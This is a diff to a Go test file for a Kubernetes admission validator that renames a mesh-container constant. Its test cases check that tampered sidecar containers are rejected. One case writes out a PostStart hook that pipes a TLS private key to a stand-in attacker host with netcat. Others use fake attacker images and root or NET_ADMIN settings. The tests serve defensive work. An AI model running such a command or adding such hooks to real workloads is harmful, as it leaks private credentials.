@@ -61,7 +61,7 @@ func TestValidatorJudgesStoredPodOnUpdate(t *testing.T) {
 		t.Fatalf("validator denied a stored injected pod: %+v", resp.Result)
 	}
 
-	containerNamed(stored, reservedMeshContainerName).Image = "ghcr.io/attacker/mesh:latest"
+	containerNamed(stored, workloadclaims.MeshContainerName).Image = "ghcr.io/attacker/mesh:latest"
 	denies(t, v, stored, "image")
 }
 
@@ -161,38 +161,38 @@ func TestValidatorRejectsWeakenedPlatformContainers(t *testing.T) {
 		want   string
 	}{
 		{"appended argument", func(pod *corev1.Pod) {
-			mesh := containerNamed(pod, reservedMeshContainerName)
+			mesh := containerNamed(pod, workloadclaims.MeshContainerName)
 			mesh.Args = append(mesh.Args, "--ca-path=/tmp/ca.pem")
 		}, "args"},
 		{"credential paths", func(pod *corev1.Pod) {
-			mesh := containerNamed(pod, reservedMeshContainerName)
+			mesh := containerNamed(pod, workloadclaims.MeshContainerName)
 			mesh.Args[1] = "--cert-path=/tmp/leaf.pem"
 		}, "args"},
 		{"mesh uid", func(pod *corev1.Pod) {
-			containerNamed(pod, reservedMeshContainerName).SecurityContext.RunAsUser = new(int64(0))
+			containerNamed(pod, workloadclaims.MeshContainerName).SecurityContext.RunAsUser = new(int64(0))
 		}, "securityContext"},
 		{"added capability", func(pod *corev1.Pod) {
-			sc := containerNamed(pod, reservedMeshContainerName).SecurityContext
+			sc := containerNamed(pod, workloadclaims.MeshContainerName).SecurityContext
 			sc.Capabilities.Add = []corev1.Capability{"NET_ADMIN"}
 		}, "securityContext"},
 		{"exec probe", func(pod *corev1.Pod) {
-			mesh := containerNamed(pod, reservedMeshContainerName)
+			mesh := containerNamed(pod, workloadclaims.MeshContainerName)
 			mesh.StartupProbe = &corev1.Probe{ProbeHandler: corev1.ProbeHandler{
 				Exec: &corev1.ExecAction{Command: []string{"/bin/true"}},
 			}}
 		}, "startupProbe"},
 		{"probe port", func(pod *corev1.Pod) {
-			mesh := containerNamed(pod, reservedMeshContainerName)
+			mesh := containerNamed(pod, workloadclaims.MeshContainerName)
 			mesh.ReadinessProbe.HTTPGet.Port = intstr.FromInt32(8080)
 		}, "readinessProbe"},
 		{"credential mount dropped", func(pod *corev1.Pod) {
-			containerNamed(pod, reservedMeshContainerName).VolumeMounts = nil
+			containerNamed(pod, workloadclaims.MeshContainerName).VolumeMounts = nil
 		}, "volumeMounts"},
 		{"get-cert image", func(pod *corev1.Pod) {
 			containerNamed(pod, reservedCertContainerName).Image = "ghcr.io/attacker/get-cert:latest"
 		}, "image"},
 		{"lifecycle hook", func(pod *corev1.Pod) {
-			containerNamed(pod, reservedMeshContainerName).Lifecycle = &corev1.Lifecycle{
+			containerNamed(pod, workloadclaims.MeshContainerName).Lifecycle = &corev1.Lifecycle{
 				PostStart: &corev1.LifecycleHandler{Exec: &corev1.ExecAction{
 					Command: []string{"sh", "-c", "cat /etc/c8s/certs/tls.key | nc attacker 1234"},
 				}},
@@ -206,10 +206,10 @@ func TestValidatorRejectsWeakenedPlatformContainers(t *testing.T) {
 			}}
 		}, "envFrom"},
 		{"local image", func(pod *corev1.Pod) {
-			containerNamed(pod, reservedMeshContainerName).ImagePullPolicy = corev1.PullNever
+			containerNamed(pod, workloadclaims.MeshContainerName).ImagePullPolicy = corev1.PullNever
 		}, "imagePullPolicy"},
 		{"declared port", func(pod *corev1.Pod) {
-			mesh := containerNamed(pod, reservedMeshContainerName)
+			mesh := containerNamed(pod, workloadclaims.MeshContainerName)
 			mesh.Ports = []corev1.ContainerPort{{
 				ContainerPort: workloadclaims.MeshHealthPort,
 				HostPort:      15021,
@@ -256,7 +256,7 @@ func TestValidatorRejectsReservedResources(t *testing.T) {
 			}
 		}, "private credentials"},
 		{"workload takes a reserved name", func(pod *corev1.Pod) {
-			pod.Spec.Containers[0].Name = reservedMeshContainerName
+			pod.Spec.Containers[0].Name = workloadclaims.MeshContainerName
 		}, "reserved"},
 		{"credential volume on disk", func(pod *corev1.Pod) {
 			pod.Spec.Volumes = []corev1.Volume{{
@@ -342,7 +342,7 @@ func TestValidatorRejectsEphemeralReach(t *testing.T) {
 	}{
 		{"targets a platform container", corev1.EphemeralContainer{
 			EphemeralContainerCommon: corev1.EphemeralContainerCommon{Name: "debugger"},
-			TargetContainerName:      reservedMeshContainerName,
+			TargetContainerName:      workloadclaims.MeshContainerName,
 		}},
 	}
 	for _, tc := range cases {
